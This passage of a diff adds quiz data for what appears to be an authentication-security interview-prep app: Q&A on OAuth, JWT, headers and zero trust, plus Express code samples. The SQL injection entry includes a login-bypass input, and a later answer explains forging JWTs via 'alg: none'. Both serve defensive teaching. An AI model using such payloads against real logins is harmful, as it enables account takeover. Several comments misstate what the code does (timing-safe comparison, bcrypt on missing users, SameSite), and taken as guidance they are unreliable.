+   4. <strong>Version claim</strong> — store <code>tokenVersion</code> in DB. JWT includes version. Mismatch = revoked. (DB lookup on every request)<br><br>
+   There is no perfect stateless revocation — always combine short expiry with refresh tokens.`,
+   followup:['What is the JTI claim?','What is token introspection?']}
+],
+3:[
+  {id:'a3_1',q:'What is PKCE (Proof Key for Code Exchange) and why is it needed?',
+   a:`PKCE prevents authorization code interception attacks in public clients (mobile/SPA apps that can't keep secrets).<br><br>
+   <div class="cb"><pre>// PKCE Flow
+// 1. Client generates random code_verifier
+const codeVerifier = crypto.randomBytes(32).toString('base64url');
+
+// 2. Client derives code_challenge
+const codeChallenge = crypto.createHash('sha256')
+  .update(codeVerifier).digest('base64url');
+
+// 3. Send challenge in auth request (attacker can see this)
+GET /auth?code_challenge=HASH&code_challenge_method=S256&...
+
+// 4. After getting auth code, send ORIGINAL verifier to exchange:
+POST /token { code, code_verifier: "original-secret" }
+
+// 5. Server recomputes hash — matches only if correct verifier
+// Attacker intercepted the code but doesn't have the verifier!</pre><span class="cbl">JS</span></div>
+   PKCE is now required for all public OAuth clients (RFC 9700).`,
+   followup:['Why can a mobile app not keep a client_secret?']},
+
+  {id:'a3_2',q:'What are security headers? Name and explain the most important ones.',imp:true,
+   a:`Security headers instruct the browser on how to handle the page securely.<br><br>
+   <div class="ans"><table><tr><th>Header</th><th>Purpose</th><th>Example</th></tr>
+   <tr><td>Content-Security-Policy</td><td>Restricts what resources can load (prevents XSS)</td><td><code>default-src 'self'</code></td></tr>
+   <tr><td>Strict-Transport-Security</td><td>Force HTTPS (HSTS)</td><td><code>max-age=31536000; includeSubDomains</code></td></tr>
+   <tr><td>X-Frame-Options</td><td>Prevents clickjacking (iframes)</td><td><code>DENY</code></td></tr>
+   <tr><td>X-Content-Type-Options</td><td>Prevents MIME sniffing</td><td><code>nosniff</code></td></tr>
+   <tr><td>Referrer-Policy</td><td>Controls Referer header leakage</td><td><code>strict-origin-when-cross-origin</code></td></tr>
+   <tr><td>Permissions-Policy</td><td>Restricts browser features (camera, mic)</td><td><code>camera=(), microphone=()</code></td></tr>
+   </table></div>`,
+   followup:['What is clickjacking?','How do you test security headers?']},
+
+  {id:'a3_3',q:'What is the difference between HS256 and RS256 JWT signing?',
+   a:`<div class="ans"><table><tr><th></th><th>HS256 (Symmetric)</th><th>RS256 (Asymmetric)</th></tr>
+   <tr><td>Algorithm</td><td>HMAC-SHA256</td><td>RSA-SHA256</td></tr>
+   <tr><td>Keys</td><td>One shared secret</td><td>Private key (sign) + Public key (verify)</td></tr>
+   <tr><td>Who can verify?</td><td>Only parties with secret</td><td>Anyone with public key (publishable)</td></tr>
+   <tr><td>Use when</td><td>Single server, trusted internal</td><td>Multiple services, third parties</td></tr>
+   </table></div>
+   RS256 is better for microservices: auth service signs with private key, all other services verify with public key (published at <code>/.well-known/jwks.json</code>) — private key never leaves auth service.`,
+   followup:['What is JWKS (JSON Web Key Set)?','What is ES256 (ECDSA)?']},
+
+  {id:'a3_4',q:'What is a credential stuffing attack? How do you defend against it?',
+   a:`<strong>Credential stuffing</strong> — attackers use username/password lists from breached databases to try to log in to other sites (exploiting password reuse).<br><br>
+   <strong>Defences:</strong><br>
+   • <strong>Rate limiting</strong> — limit login attempts per IP/username<br>
+   • <strong>CAPTCHA</strong> — bot detection after failed attempts<br>
+   • <strong>MFA/2FA</strong> — stolen password alone isn't enough<br>
+   • <strong>Leaked password check</strong> — check against HaveIBeenPwned API on registration/login<br>
+   • <strong>IP reputation</strong> — block known bot IPs<br>
+   • <strong>Device fingerprinting</strong> — flag logins from new devices<br>
+   • <strong>Passwordless/Passkeys</strong> — eliminate passwords entirely`,
+   followup:['What is the HaveIBeenPwned API?','What is brute force vs credential stuffing?']},
+
+  {id:'a3_5',q:'What is SQL injection in authentication context and how do you prevent it?',
+   a:`SQL injection occurs when user input is concatenated into SQL queries, allowing attackers to manipulate the query logic.<br><br>
+   <strong>Classic auth bypass:</strong><br>
+   <div class="cb"><pre>// VULNERABLE — never do this!
+const sql = \`SELECT * FROM users WHERE email='\${email}' AND password='\${password}'\`;
+// Attacker input: email = "admin@test.com' OR '1'='1' --"
+// Becomes: ... WHERE email='admin@test.com' OR '1'='1' --' AND password='...'
+// Logs in as admin without knowing the password!
+
+// SAFE — always use parameterised queries
+const sql = 'SELECT * FROM users WHERE email = $1 AND password_hash = $2';
+const { rows } = await db.query(sql, [email, passwordHash]);
+// Inputs are treated as data, not SQL — injection impossible</pre><span class="cbl">JS</span></div>`,
+   followup:['What is a prepared statement?','What is an ORM and does it prevent SQL injection?']},
+
+  {id:'a3_6',q:'What is the OWASP Top 10? Name and explain the top 5 (2021).',imp:true,
+   a:`OWASP Top 10 is the most critical web application security risks:<br><br>
+   1. <strong>Broken Access Control</strong> — user can access resources/actions they shouldn't (most common, was #5 in 2017)<br>
+   2. <strong>Cryptographic Failures</strong> — sensitive data exposed due to weak/no encryption (plain-text passwords, HTTP)<br>
+   3. <strong>Injection</strong> — SQL, LDAP, OS command injection via unsanitized input<br>
+   4. <strong>Insecure Design</strong> — missing security controls in architecture/design phase<br>
+   5. <strong>Security Misconfiguration</strong> — default credentials, error messages exposing stack traces, open S3 buckets<br><br>
+   Also notable: 6. Vulnerable & Outdated Components, 7. Identification & Authentication Failures (broken auth).`,
+   followup:['What was #1 in 2017 vs 2021?']},
+
+  {id:'a3_7',q:'What is token introspection and when is it better than JWT?',
+   a:`Token introspection (RFC 7662) is an OAuth 2.0 endpoint where a resource server can verify a token's validity in real-time.<br><br>
+   <div class="cb"><pre>// Resource server calls auth server to verify token
+POST /introspect
+Authorization: Basic [resource-server-credentials]
+{ "token": "user-access-token" }
+
+// Auth server responds:
+{
+  "active": true,
+  "sub": "user_123",
+  "scope": "read write",
+  "exp": 1700003600
+}
+// active: false = token is invalid/revoked</pre><span class="cbl">JS</span></div>
+   <strong>Better than JWT when:</strong> you need real-time revocation, tokens need to be truly stateless on the client, or the token format must be opaque (no payload to decode). Trade-off: extra network hop per request.`,
+   followup:['What is the performance cost of introspection at scale?']},
+
+  {id:'a3_8',q:'How do you implement rate limiting on login endpoints?',
+   a:`Protect login endpoints against brute force and credential stuffing:<br><br>
+   <div class="cb"><pre>const rateLimit = require('express-rate-limit');
+
+// Progressive lockout: more attempts = longer lockout
+const loginLimiter = rateLimit({
+  windowMs: 15 * 60 * 1000, // 15 minutes
+  max: 10, // 10 attempts per window per IP
+  message: { error: 'Too many login attempts, try again in 15 minutes' },
+  standardHeaders: true,
+  legacyHeaders: false,
+  // Key by IP + username to prevent distributed attacks
+  keyGenerator: (req) => \`\${req.ip}:\${req.body.email || ''}\`
+});
+
+app.post('/auth/login', loginLimiter, loginHandler);
+
+// Also add account lockout after N failures
+// Store failed attempts in Redis with TTL</pre><span class="cbl">JS</span></div>
+   Always key by both IP AND username — distributed attacks use many IPs.`,
+   followup:['How do you handle legitimate users behind a shared IP (NAT, VPN)?']}
+],
+4:[
+  {id:'a4_1',q:'What is Zero Trust Architecture? How does it change auth design?',imp:true,
+   a:`Zero Trust = <strong>"Never trust, always verify"</strong> — no implicit trust based on network location. Every request must be authenticated and authorized, even inside the internal network.<br><br>
+   <strong>Core principles:</strong><br>
+   1. Verify explicitly — authenticate every request (device identity, user identity, context)<br>
+   2. Least privilege access — grant minimum permissions needed<br>
+   3. Assume breach — design as if the network is already compromised<br><br>
+   <strong>Implementation for APIs:</strong><br>
+   • mTLS between all services (service identity)<br>
+   • Short-lived tokens (minutes, not hours)<br>
+   • Per-request authorization checks (not "trusted network")<br>
+   • Continuous monitoring and anomaly detection<br>
+   • Service mesh (Istio/Linkerd) to enforce policies`,
+   followup:['What is BeyondCorp?','How does Zero Trust relate to microservices?']},
+
+  {id:'a4_2',q:'How do you design authentication for a microservices system?',
+   a:`<strong>Pattern: Centralized Auth Service + JWT propagation</strong><br><br>
+   <div class="cb"><pre>// Architecture:
+Client → API Gateway → Auth Service (validate token)
+                     → Service A (receives JWT in header)
+                     → Service B (receives JWT in header)
+
+// API Gateway responsibilities:
+// 1. Validate JWT signature (using public key from auth service JWKS)
+// 2. Check expiry, audience (aud claim = target service)
+// 3. Forward validated user context to downstream services
+
+// Between services (service-to-service):
+// Use mTLS certificates for service identity
+// Issue short-lived service tokens (not user tokens)
+
+// Token claims for microservices:
+{
+  "sub": "user_123",
+  "roles": ["user"],
+  "org": "acme",
+  "aud": ["products-service"],
+  "iat": ..., "exp": ...  // 15 min max
+}</pre><span class="cbl">JS</span></div>`,
+   followup:['What is the difference between user tokens and service tokens?']},
+
+  {id:'a4_3',q:'How do you manage secrets securely in production?',
+   a:`<strong>Never hardcode secrets</strong> in code, config files, or Docker images.<br><br>
+   <strong>Approaches (best to worst):</strong><br>
+   1. <strong>HashiCorp Vault</strong> — dynamic secrets, auto-rotation, fine-grained policies, audit logs<br>
+   2. <strong>AWS Secrets Manager / GCP Secret Manager</strong> — cloud-managed, auto-rotation, IAM-controlled<br>
+   3. <strong>Kubernetes Secrets</strong> — base64 encoded (not encrypted by default!) — enable encryption at rest<br>
+   4. <strong>Environment variables</strong> — set at deploy time, never in code — minimum viable approach<br><br>
+   <strong>Best practices:</strong><br>
+   • Rotate secrets regularly (automated)<br>
+   • Use short-lived credentials where possible (IAM roles, not static keys)<br>
+   • Audit all secret access<br>
+   • Never log secrets — scan logs for accidental exposure`,
+   followup:['What is a dynamic secret?','What is Vault Agent sidecar?']},
+
+  {id:'a4_4',q:'What is threat modelling (STRIDE)? How do you apply it to an auth system?',
+   a:`Threat modelling systematically identifies security threats during design.<br><br>
+   <strong>STRIDE framework:</strong><br>
+   <div class="ans"><table><tr><th>Letter</th><th>Threat</th><th>Auth example</th></tr>
+   <tr><td>S</td><td>Spoofing (identity)</td><td>Forged JWT, stolen session cookie</td></tr>
+   <tr><td>T</td><td>Tampering (data)</td><td>Modified JWT payload (if no signature)</td></tr>
+   <tr><td>R</td><td>Repudiation</td><td>User denies making a request (need audit logs)</td></tr>
+   <tr><td>I</td><td>Information disclosure</td><td>JWT leaking roles, error messages revealing usernames</td></tr>
+   <tr><td>D</td><td>Denial of Service</td><td>Login endpoint brute force</td></tr>
+   <tr><td>E</td><td>Elevation of privilege</td><td>IDOR — user modifies others' data, JWT alg confusion</td></tr>
+   </table></div>`,
+   followup:['What other threat modelling frameworks exist (PASTA, VAST)?']},
+
+  {id:'a4_5',q:'What compliance requirements affect authentication? (GDPR, SOC2, PCI-DSS)',
+   a:`<strong>GDPR (EU data privacy):</strong><br>
+   • User consent for data collection<br>
+   • Right to erasure — delete user accounts and their data<br>
+   • Data breach notification within 72 hours<br>
+   • Encrypt personal data at rest and in transit<br><br>
+   <strong>SOC 2 (service org controls):</strong><br>
+   • MFA required for admin access<br>
+   • Audit logs for all access<br>
+   • Access reviews (quarterly)<br>
+   • Least privilege enforcement<br><br>
+   <strong>PCI-DSS (payment card):</strong><br>
+   • Strong cryptography for cardholder data<br>
+   • Unique user IDs (no shared accounts)<br>
+   • Password complexity requirements<br>
+   • 2FA for all remote access<br>
+   • Session timeout after 15 minutes idle`,
+   followup:['What is SOC 2 Type I vs Type II?']},
+
+  {id:'a4_6',q:'What is SPIFFE/SPIRE and workload identity?',
+   a:`<strong>SPIFFE</strong> (Secure Production Identity Framework For Everyone) — open standard for workload identity using X.509 certificates.<br>
+   <strong>SPIRE</strong> — reference implementation of SPIFFE.<br><br>
+   <strong>Problem it solves:</strong> In microservices/Kubernetes, how does Service A prove its identity to Service B without hardcoded API keys?<br><br>
+   <strong>How it works:</strong><br>
+   1. Each workload gets a SPIFFE ID: <code>spiffe://example.org/ns/prod/sa/payments</code><br>
+   2. SPIRE issues short-lived X.509 SVIDs (SPIFFE Verifiable Identity Document)<br>
+   3. Services use these certs for mTLS — certificates auto-rotate<br>
+   4. No secrets to manage, no hardcoded credentials<br><br>
+   Used by Istio, Envoy, Kubernetes — the foundation of Zero Trust service-to-service auth.`,
+   followup:['How does Kubernetes service account token projection relate to SPIFFE?']}
+]
+};
+
+const CODE = {
+1:[
+  {id:'ac1_1',title:'bcrypt Password Hash & Compare',diff:'easy',
+   desc:'Securely hash a password on registration and compare on login using bcrypt.',
+   code:`const bcrypt = require('bcrypt');
+
+const SALT_ROUNDS = 12; // 2^12 iterations — increase if hardware gets faster
+
+// Registration
+async function hashPassword(plaintext) {
+  return bcrypt.hash(plaintext, SALT_ROUNDS);
+}
+
+// Login
+async function verifyPassword(plaintext, hash) {
+  return bcrypt.compare(plaintext, hash); // constant-time comparison
+}
+
+// Express route example
+app.post('/register', async (req, res) => {
+  const { email, password } = req.body;
+  if (password.length < 8) return res.status(422).json({ error: 'Password too short' });
+
+  const hash = await hashPassword(password);
+  const user = await db.query(
+    'INSERT INTO users (email, password_hash) VALUES ($1, $2) RETURNING id',
+    [email, hash]
+  );
+  res.status(201).json({ id: user.rows[0].id });
+});
+
+app.post('/login', async (req, res) => {
+  const { email, password } = req.body;
+  const { rows } = await db.query('SELECT * FROM users WHERE email = $1', [email]);
+  const user = rows[0];
+
+  // Always run bcrypt.compare even if user not found (prevents timing-based user enumeration)
+  const valid = user && await verifyPassword(password, user.password_hash);
+  if (!valid) return res.status(401).json({ error: 'Invalid credentials' });
+
+  req.session.userId = user.id;
+  res.json({ message: 'Logged in' });
+});`,complexity:'bcrypt: O(2^cost) intentionally slow; compare: constant-time'},
+
+  {id:'ac1_2',title:'Express Session Middleware Setup',diff:'easy',
+   desc:'Configure express-session with secure options for production use.',
+   code:`const session = require('express-session');
+const RedisStore = require('connect-redis').default;
+const { createClient } = require('redis');
+
+const redisClient = createClient({ url: process.env.REDIS_URL });
+redisClient.connect();
+
+app.use(session({
+  store: new RedisStore({ client: redisClient }),
+  secret: process.env.SESSION_SECRET, // min 32 chars, from env
+  resave: false,
+  saveUninitialized: false,
+  name: 'sid', // don't use default 'connect.sid' (fingerprinting)
+  cookie: {
+    httpOnly: true,          // JS can't read cookie
+    secure: process.env.NODE_ENV === 'production', // HTTPS only in prod
+    sameSite: 'lax',         // CSRF protection
+    maxAge: 24 * 60 * 60 * 1000  // 24 hours
+  }
+}));
+
+// Protect routes
+function requireAuth(req, res, next) {
+  if (!req.session.userId) {
+    return res.status(401).json({ error: 'Authentication required' });
+  }
+  next();
+}
+
+app.get('/profile', requireAuth, async (req, res) => {
+  const user = await getUserById(req.session.userId);
+  res.json(user);
+});
+
+// Logout — destroy session
+app.post('/logout', (req, res) => {
+  req.session.destroy(err => {
+    res.clearCookie('sid');
+    res.json({ message: 'Logged out' });
+  });
+});`,complexity:'Session lookup: O(1) with Redis hash'},
+
+  {id:'ac1_3',title:'Login Route with Proper Status Codes',diff:'easy',
+   desc:'Login endpoint that returns correct HTTP status codes for different failure scenarios.',
+   code:`app.post('/auth/login', async (req, res) => {
+  const { email, password } = req.body;
+
+  // 400 — missing required fields
+  if (!email || !password) {
+    return res.status(400).json({
+      error: { code: 'MISSING_FIELDS', message: 'Email and password are required' }
+    });
+  }
+
+  // 422 — invalid format
+  if (!email.includes('@')) {
+    return res.status(422).json({
+      error: { code: 'INVALID_EMAIL', message: 'Email format is invalid' }
+    });
+  }
+
+  const user = await db.findByEmail(email);
+
+  // 401 — invalid credentials (don't distinguish user-not-found vs wrong-password)
+  if (!user || !await bcrypt.compare(password, user.passwordHash)) {
+    return res.status(401).json({
+      error: { code: 'INVALID_CREDENTIALS', message: 'Invalid email or password' }
+    });
+    // Vague message on purpose — don't confirm whether email exists
+  }
+
+  // 403 — account disabled
+  if (user.status === 'suspended') {
+    return res.status(403).json({
+      error: { code: 'ACCOUNT_SUSPENDED', message: 'Your account has been suspended' }
+    });
+  }
+
+  // 200 — success
+  const token = generateJWT(user);
+  res.json({ token, user: { id: user.id, email: user.email } });
+});`,complexity:'O(n) bcrypt compare dominates'}
+],
+2:[
+  {id:'ac2_1',title:'JWT Sign & Verify Middleware',diff:'medium',
+   desc:'Issue JWTs on login and authenticate subsequent requests with a middleware.',
+   code:`const jwt = require('jsonwebtoken');
+
+const ACCESS_SECRET = process.env.JWT_SECRET;
+const ACCESS_EXPIRY = '15m';
+
+// Issue token
+function signToken(userId, role) {
+  return jwt.sign(
+    { sub: userId, role, iat: Math.floor(Date.now() / 1000) },
+    ACCESS_SECRET,
+    { expiresIn: ACCESS_EXPIRY, algorithm: 'HS256' }
+  );
+}
+
+// Verify middleware
+function authenticate(req, res, next) {
+  const authHeader = req.headers.authorization;
+  if (!authHeader?.startsWith('Bearer ')) {
+    return res.status(401).json({ error: 'Missing or invalid Authorization header' });
+  }
+
+  const token = authHeader.split(' ')[1];
+  try {
+    const payload = jwt.verify(token, ACCESS_SECRET, {
+      algorithms: ['HS256'],    // explicitly specify — prevents alg:none attacks
+      audience: 'my-api',       // validate audience
+    });
+    req.user = payload;
+    next();
+  } catch (err) {
+    if (err.name === 'TokenExpiredError') {
+      return res.status(401).json({ error: 'Token expired', code: 'TOKEN_EXPIRED' });
+    }
+    return res.status(401).json({ error: 'Invalid token' });
+  }
+}
+
+// Role-based authorization
+function authorize(...roles) {
+  return (req, res, next) => {
+    if (!roles.includes(req.user.role)) {
+      return res.status(403).json({ error: 'Insufficient permissions' });
+    }
+    next();
+  };
+}
+
+app.get('/admin', authenticate, authorize('admin'), (req, res) => {
+  res.json({ message: 'Admin area', user: req.user });
+});`,complexity:'JWT verify: O(1) — HMAC computation + base64 decode'},
+
+  {id:'ac2_2',title:'Refresh Token Flow with Rotation',diff:'medium',
+   desc:'Issue access + refresh tokens on login with refresh token rotation.',
+   code:`const crypto = require('crypto');
+
+// Store refresh tokens in DB (never in JWT itself)
+const refreshTokenStore = new Map(); // Use PostgreSQL/Redis in production
+
+function generateTokens(userId) {
+  const accessToken = jwt.sign(
+    { sub: userId },
+    process.env.JWT_SECRET,
+    { expiresIn: '15m' }
+  );
+  const refreshToken = crypto.randomBytes(40).toString('hex');
+  refreshTokenStore.set(refreshToken, {
+    userId,
+    createdAt: Date.now(),
+    expiresAt: Date.now() + 7 * 24 * 60 * 60 * 1000 // 7 days
+  });
+  return { accessToken, refreshToken };
+}
+
+app.post('/auth/refresh', (req, res) => {
+  const { refreshToken } = req.body;
+  if (!refreshToken) return res.status(400).json({ error: 'Refresh token required' });
+
+  const record = refreshTokenStore.get(refreshToken);
+
+  if (!record || Date.now() > record.expiresAt) {
+    return res.status(401).json({ error: 'Invalid or expired refresh token' });
+  }
+
+  // Rotation: invalidate old token immediately
+  refreshTokenStore.delete(refreshToken);
+
+  // Issue new pair
+  const tokens = generateTokens(record.userId);
+  res.json(tokens);
+});`,complexity:'O(1) with hash map store'},
+
+  {id:'ac2_3',title:'CSRF Token Middleware',diff:'medium',
+   desc:'Implement double-submit cookie pattern for CSRF protection.',
+   code:`const crypto = require('crypto');
+
+// Double Submit Cookie pattern
+function generateCsrfToken() {
+  return crypto.randomBytes(32).toString('hex');
+}
+
+// Middleware: set CSRF token in readable cookie
+function setCsrfToken(req, res, next) {
+  if (!req.cookies.csrfToken) {
+    const token = generateCsrfToken();
+    // SameSite=None so JS can read it, but Secure
+    res.cookie('csrfToken', token, { httpOnly: false, secure: true, sameSite: 'none' });
+    res.locals.csrfToken = token;
+  } else {
+    res.locals.csrfToken = req.cookies.csrfToken;
+  }
+  next();
+}
+
+// Middleware: validate CSRF on state-changing requests
+function verifyCsrf(req, res, next) {
+  const methods = ['POST', 'PUT', 'PATCH', 'DELETE'];
+  if (!methods.includes(req.method)) return next();
+
+  const cookieToken = req.cookies.csrfToken;
+  const headerToken = req.headers['x-csrf-token'];
+
+  if (!cookieToken || cookieToken !== headerToken) {
+    return res.status(403).json({ error: 'CSRF token mismatch' });
+  }
+  next();
+}
+
+app.use(setCsrfToken);
+app.use(verifyCsrf);
+// Client: read csrfToken cookie, send as X-CSRF-Token header`,complexity:'O(1) — constant-time string comparison'}
+],
+3:[
+  {id:'ac3_1',title:'Security Headers Middleware',diff:'medium',
+   desc:'Add all essential security headers to every response.',
+   code:`function securityHeaders(req, res, next) {
+  // Prevents MIME type sniffing
+  res.setHeader('X-Content-Type-Options', 'nosniff');
+
+  // Clickjacking protection
+  res.setHeader('X-Frame-Options', 'DENY');
+
+  // Force HTTPS for 1 year, include subdomains
+  res.setHeader('Strict-Transport-Security', 'max-age=31536000; includeSubDomains; preload');
+
+  // Restrict what resources can load (adjust for your app)
+  res.setHeader('Content-Security-Policy', [
+    "default-src 'self'",
+    "script-src 'self'",
+    "style-src 'self' https://fonts.googleapis.com",
+    "font-src 'self' https://fonts.gstatic.com",
+    "img-src 'self' data:",
+    "object-src 'none'",
+    "base-uri 'self'",
+    "frame-ancestors 'none'"
+  ].join('; '));
+
+  // Control referrer information leakage
+  res.setHeader('Referrer-Policy', 'strict-origin-when-cross-origin');
+
+  // Disable browser features
+  res.setHeader('Permissions-Policy', 'camera=(), microphone=(), geolocation=()');
+
+  // Remove fingerprinting header
+  res.removeHeader('X-Powered-By');
+
+  next();
+}
+
+app.use(securityHeaders);`,complexity:'O(1) — constant time header setting per request'},
+
+  {id:'ac3_2',title:'Rate Limiting Login with Account Lockout',diff:'hard',
+   desc:'Progressive lockout: IP-based rate limiting + per-account failed attempt tracking.',
+   code:`const rateLimit = require('express-rate-limit');
+
+// IP-level: 20 requests per 15 min window
+const ipLimiter = rateLimit({
+  windowMs: 15 * 60 * 1000,
+  max: 20,
+  keyGenerator: req => req.ip,
+  handler: (req, res) => res.status(429).json({
+    error: 'Too many requests from this IP',
+    retryAfter: Math.ceil(req.rateLimit.resetTime / 1000)
+  })
+});
+
+// Account-level lockout (stored in Redis in production)
+const failedAttempts = new Map();
+
+async function checkAccountLockout(email) {
+  const record = failedAttempts.get(email) || { count: 0, lockedUntil: 0 };
+  if (record.lockedUntil > Date.now()) {
+    throw { status: 423, message: 'Account locked', retryAfter: record.lockedUntil };
+  }
+  return record;
+}
+
+async function recordFailedAttempt(email) {
+  const record = failedAttempts.get(email) || { count: 0, lockedUntil: 0 };
+  record.count++;
+  if (record.count >= 5) {
+    // Exponential lockout: 5min, 15min, 1hr...
+    const lockMinutes = Math.min(Math.pow(2, record.count - 5) * 5, 60);
+    record.lockedUntil = Date.now() + lockMinutes * 60000;
+  }
+  failedAttempts.set(email, record);
+}
+
+app.post('/auth/login', ipLimiter, async (req, res) => {
+  const { email, password } = req.body;
+  try { await checkAccountLockout(email); } catch (e) {
+    return res.status(e.status).json({ error: e.message });
+  }
+  const user = await findUser(email);
+  if (!user || !await bcrypt.compare(password, user.hash)) {
+    await recordFailedAttempt(email);
+    return res.status(401).json({ error: 'Invalid credentials' });
+  }
+  failedAttempts.delete(email); // Reset on success
+  res.json({ token: signToken(user.id) });
+});`,complexity:'O(1) with Redis; Map is O(1) average'},
+
+  {id:'ac3_3',title:'PKCE Flow Implementation',diff:'hard',
+   desc:'Generate code_verifier + code_challenge for PKCE OAuth flow.',
+   code:`const crypto = require('crypto');
+
+// --- Client side (browser/mobile app) ---
+
+function generateCodeVerifier() {
+  // 43-128 chars, URL-safe base64
+  return crypto.randomBytes(32).toString('base64url');
+}
+
+function generateCodeChallenge(verifier) {
+  return crypto.createHash('sha256')
+    .update(verifier)
+    .digest('base64url');
+}
+
+// Step 1: Initiate auth
+function initiateAuth() {
+  const verifier = generateCodeVerifier();
+  const challenge = generateCodeChallenge(verifier);
+  const state = crypto.randomBytes(16).toString('hex');
+
+  // Store verifier locally (session/memory)
+  sessionStorage.setItem('pkce_verifier', verifier);
+  sessionStorage.setItem('pkce_state', state);
+
+  const params = new URLSearchParams({
+    response_type: 'code',
+    client_id: 'MY_CLIENT_ID',
+    redirect_uri: 'https://myapp.com/callback',
+    scope: 'openid email',
+    state,
+    code_challenge: challenge,
+    code_challenge_method: 'S256'
+  });
+  window.location = \`https://auth.example.com/authorize?\${params}\`;
+}
+
+// Step 2: Handle callback
+async function handleCallback(code, returnedState) {
+  const state = sessionStorage.getItem('pkce_state');
+  if (returnedState !== state) throw new Error('State mismatch — possible CSRF');
+
+  const verifier = sessionStorage.getItem('pkce_verifier');
+  const res = await fetch('/auth/token', {
+    method: 'POST',
+    body: JSON.stringify({ code, code_verifier: verifier })
+  });
+  return res.json(); // { access_token, id_token }
+}`,complexity:'O(1) — constant time crypto operations'}
+],
+4:[
+  {id:'ac4_1',title:'JWT Introspection Endpoint',diff:'hard',
+   desc:'OAuth 2.0 token introspection endpoint (RFC 7662) for real-time token validation.',
+   code:`const activeTokens = new Map(); // Redis in production
+
+// Issue a token with jti (JWT ID) for revocation tracking
+function issueToken(userId) {
+  const jti = crypto.randomUUID();
+  const token = jwt.sign(
+    { sub: userId, jti },
+    process.env.JWT_SECRET,
+    { expiresIn: '15m' }
+  );
+  activeTokens.set(jti, { userId, exp: Date.now() + 15 * 60 * 1000 });
+  return { token, jti };
+}
+
+// Revoke a specific token
+function revokeToken(jti) {
+  activeTokens.delete(jti);
+}
+
+// Introspection endpoint (RFC 7662)
+app.post('/auth/introspect',
+  basicAuth({ name: 'resource-server', pass: process.env.RS_SECRET }),
+  (req, res) => {
+    const { token } = req.body;
+    try {
+      const payload = jwt.verify(token, process.env.JWT_SECRET);
+      const record = activeTokens.get(payload.jti);
+      if (!record || record.exp < Date.now()) {
+        return res.json({ active: false });
+      }
+      res.json({
+        active: true,
+        sub: payload.sub,
+        exp: payload.exp,
+        jti: payload.jti
+      });
+    } catch {
+      res.json({ active: false });
+    }
+  }
+);`,complexity:'O(1) with Redis; network hop cost is the bottleneck'},
+
+  {id:'ac4_2',title:'RBAC Middleware (Role-Based Access Control)',diff:'medium',
+   desc:'Flexible RBAC middleware with role hierarchy and resource-level permissions.',
+   code:`// Define permission matrix
+const PERMISSIONS = {
+  admin: ['read:any', 'write:any', 'delete:any'],
+  editor: ['read:any', 'write:own', 'delete:own'],
+  viewer: ['read:any']
+};
+
+function hasPermission(role, action) {
+  const perms = PERMISSIONS[role] || [];
+  if (perms.includes(action)) return true;
+  // Check wildcard
+  const [act] = action.split(':');
+  return perms.includes(\`\${act}:any\`);
+}
+
+// Middleware factory
+function can(action) {
+  return (req, res, next) => {
+    const role = req.user?.role;
+    if (!role || !hasPermission(role, action)) {
+      return res.status(403).json({
+        error: 'Forbidden',
+        required: action,
+        yourRole: role
+      });
+    }
+    // For :own scope, attach ownership check
+    if (PERMISSIONS[role]?.includes(action.replace(':any', ':own'))) {
+      req.checkOwnership = true;
+    }
+    next();
+  };
+}
+
+// Usage
+app.get('/posts', authenticate, can('read:any'), listPosts);
+app.patch('/posts/:id', authenticate, can('write:own'), async (req, res) => {
+  if (req.checkOwnership) {
+    const post = await getPost(req.params.id);
+    if (post.authorId !== req.user.sub) {
+      return res.status(403).json({ error: 'You can only edit your own posts' });
+    }
+  }
+  // proceed with update
+});`,complexity:'O(n) where n = permissions per role; use bit flags for O(1) at scale'},
+
+  {id:'ac4_3',title:'API Key Rotation with Overlap Period',diff:'hard',
+   desc:'API key management with graceful rotation — old key valid during transition period.',
+   code:`const crypto = require('crypto');
+
+// Key storage (use DB in production)
+const apiKeys = new Map();
+
+function generateApiKey(prefix = 'sk') {
+  const key = \`\${prefix}_\${crypto.randomBytes(32).toString('base64url')}\`;
+  const hash = crypto.createHash('sha256').update(key).digest('hex');
+  return { key, hash }; // Store only hash, return raw key ONCE
+}
+
+// Issue new key (and optionally keep old one valid during overlap)
+app.post('/api-keys/rotate', authenticate, async (req, res) => {
+  const userId = req.user.sub;
+  const { overlapMinutes = 60 } = req.body; // Grace period for clients to update
+
+  // Find existing key
+  const existing = [...apiKeys.entries()]
+    .find(([_, v]) => v.userId === userId && !v.supersededAt);
+
+  if (existing) {
+    const [hash, record] = existing;
+    // Mark old key as superseded — expires after overlap period
+    apiKeys.set(hash, {
+      ...record,
+      supersededAt: Date.now(),
+      expiresAt: Date.now() + overlapMinutes * 60000
+    });
+  }
+
+  const { key, hash } = generateApiKey();
+  apiKeys.set(hash, { userId, createdAt: Date.now(), expiresAt: null });
+
+  res.json({ apiKey: key, message: \`Old key valid for \${overlapMinutes} more minutes\` });
+});
+
+// Validation middleware
+function validateApiKey(req, res, next) {
+  const key = req.headers['x-api-key'];
+  if (!key) return res.status(401).json({ error: 'API key required' });
+
+  const hash = crypto.createHash('sha256').update(key).digest('hex');
+  const record = apiKeys.get(hash);
+
+  if (!record) return res.status(401).json({ error: 'Invalid API key' });
+  if (record.expiresAt && record.expiresAt < Date.now()) {
+    apiKeys.delete(hash);
+    return res.status(401).json({ error: 'API key expired — please use new key' });
+  }
+
+  req.apiKeyUserId = record.userId;
+  next();
+}`,complexity:'O(1) with hash map; use indexed DB for production scale'}
+]
+};
+
+const TRICKY = {
+3:[
+  {q:'Can you truly log out a user if you use stateless JWTs?',
+   a:'Not without additional state. A JWT is valid until it expires — there is no built-in revocation. The practical answer: (1) Keep access tokens very short-lived (15 min), (2) Store refresh tokens server-side and invalidate on logout, (3) If you need true immediate revocation, maintain a token blacklist (Redis set of revoked JTIs) checked on each request. This adds state, but only for revoked tokens — much smaller than storing all valid tokens.'},
+  {q:'Why is "alg: none" in a JWT a critical security vulnerability?',
+   a:'"alg: none" means "no signature" — the JWT has no integrity protection. If a library accepts this, an attacker can forge any JWT: change the payload (escalate role to admin), remove the signature entirely, and the server accepts it as valid. Always explicitly specify allowed algorithms in your JWT library: <code>jwt.verify(token, secret, { algorithms: [\'HS256\'] })</code>. Never trust the alg claim from the token itself to decide how to verify it.'},
+  {q:'JWT is "stateless" — but is it really stateless if you check a blacklist?',
